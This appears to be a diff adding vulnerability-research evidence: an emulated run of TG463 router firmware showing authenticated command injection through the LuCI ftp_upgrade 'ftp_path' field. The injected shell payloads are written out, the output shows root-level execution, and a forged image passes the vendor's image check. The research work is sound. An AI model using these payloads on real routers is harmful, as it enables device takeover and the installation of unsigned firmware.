@@ -1,0 +1,72 @@
+[L1] full-system QEMU 10.2.1: qemu-system-mipsel -M malta -cpu 24Kf -m 256 -accel tcg, one VM
+     kernel vmlinux-4.19.0-21-4kc-malta, vendor TG463 rootfs (SquashFS at 0x200000) packed byte for byte as
+     vendor /sbin/init (procd) and uhttpd started by the firmware's own init scripts
+     -nic user,model=pcnet,restrict=on,hostfwd=tcp:127.0.0.1:45075-192.168.1.1:80 ; VM stopped with SIGTERM
+     raw captures: emulation_evidence/poc/run_l1_fullsystem/{vm.log,poc_http.txt,observer.log,console.log}
+
+--- host driver log (emulation_evidence/poc/run_l1_fullsystem/vm.log) ---
++35.1s HTTP 80 reachable through hostfwd 127.0.0.1:45075 -> 192.168.1.1:80
++35.7s 1-unauth-post POST /cgi-bin/luci/admin/administrate/ftp_upgrade -> 200 OK body_bytes 2061
++35.7s 2-unauth-marker GET /b0616_poc.txt -> 404 Not Found body_bytes 80
++36.3s 3-login POST /cgi-bin/luci -> 200 OK body_bytes 11042
++37.3s 4-auth-page GET /cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade -> 200 OK body_bytes 4157
++37.9s 5-inject-p1 POST /cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade -> 200 OK body_bytes 4568
++37.9s 6-marker GET /b0616_poc.txt -> 200 OK body_bytes 366
++39.0s 7-inject-p2 POST /cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade -> 200 OK body_bytes 4794
++39.0s 8-gate GET /b0616_gate.txt -> 200 OK body_bytes 225
++50.0s reaped pid 424209 rc= 0
++50.0s qemu-system processes left for this run: 0
+
+--- HTTP exchange, condensed from emulation_evidence/poc/run_l1_fullsystem/poc_http.txt ---
+[1] negative control: the injection POST sent WITHOUT a session cookie
+    POST /cgi-bin/luci/admin/administrate/ftp_upgrade   (same form fields as in [5])
+    -> 200 OK
+       page body is the login form: <h2><a id="content" name="content">Authorization Required</a></h2>
+[2] GET /b0616_poc.txt   -> 404 Not Found   (nothing was executed)
+[3] login: POST /cgi-bin/luci   username=admin&password=admin
+    <- Set-Cookie: sysauth=<32-hex>; path=/cgi-bin/luci/;stok=<32-hex>
+[4] GET /cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade   (session cookie)
+    -> 200 OK
+       <input type="hidden" name="ftp_flash" id="ftp_flash" value="1" />
+       <input type="text" class="cbi-input-text" name="ftp_path" id="ftp_path" value="/firmware.img">
+[5] POST /cgi-bin/luci/;stok=<token>/admin/administrate/ftp_upgrade   (session cookie)
+    form fields: save_config=2 ftp_flash=2 ftp_ip=127.0.0.1 ftp_port=2121 ftp_username=u ftp_password=p
+    ftp_path (URL-decoded) =
+      x; { echo '== B06-16 PoC: command injected through ftp_path =='; date; id; uname -a;
+      echo "parent: $(tr '\0' ' ' </proc/$PPID/cmdline)"; echo "grandparent: $(tr '\0' ' '
+      </proc/$(grep PPid /proc/$PPID/status | cut -f2)/cmdline)"; } > /www/b0616_poc.txt
+      2>&1; #
+    -> 200 OK
+       page text: <div class="cbi-section-error">The uploaded image file does not contain a
+       supported format. Make sure that you choose the generic image format for your platform.
+       </div>
+       (curl was cut off by the ";" and "#", so no image was downloaded and sysupgrade was not reached)
+[6] GET /b0616_poc.txt   -> 200 OK   Content-Length: 366
+       == B06-16 PoC: command injected through ftp_path ==
+       Mon Dec 28 23:23:41 GMT 2026
+       uid=0(admin) gid=0(root)
+       Linux router 4.19.0-21-4kc-malta #1 SMP Debian 4.19.249-2 (2022-06-30) mips GNU/Linux
+       parent: /usr/bin/lua /www/cgi-bin/luci
+       grandparent: /usr/sbin/uhttpd -f -h /www -r router -x /cgi-bin -u /ubus -t 300 -T 30 -k 20
+       -A 1 -n 3 -N 100 -p 0.0.0.0:80 -p [::]:80
+[7] second POST like [5] with a ftp_path that builds a forged image in the guest and runs the vendor gate:
+    ftp_path (URL-decoded) =
+      y; { echo '== B06-16: vendor image gate on a forged image =='; head -c 32 /dev/zero >
+      /tmp/b0616_forged.img; printf 'FORGED-B0616 MT7628 MT7621 image, not vendor-signed' >>
+      /tmp/b0616_forged.img; head -c 400 /dev/zero >> /tmp/b0616_forged.img; head -c 2048
+      /dev/urandom >> /tmp/b0616_forged.img; ls -l /tmp/b0616_forged.img; .
+      /lib/functions.sh; include /lib/upgrade; platform_check_image /tmp/b0616_forged.img;
+      echo "platform_check_image(forged) rc=$?"; } > /www/b0616_gate.txt 2>&1; #
+    -> 200 OK
+[8] GET /b0616_gate.txt  -> 200 OK   Content-Length: 225
+       == B06-16: vendor image gate on a forged image ==
+       -rw-r--r--    1 admin    root          2531 Dec 28 23:23 /tmp/b0616_forged.img
+       sh: bad number
+       Image name is FORGED-B0616 MT7628 MT7621 image
+       platform_check_image(forged) rc=0
+
+--- guest observer on ttyS1 (emulation_evidence/poc/run_l1_fullsystem/observer.log, last snapshot) ---
+ls: /tmp/firmware.img: No such file or directory
+-rw-r--r-- 1 admin root 2531 Dec 28 23:23 /tmp/b0616_forged.img
+-rw-r--r-- 1 admin root 225 Dec 28 23:23 /www/b0616_gate.txt
+-rw-r--r-- 1 admin root 366 Dec 28 23:23 /www/b0616_poc.txt
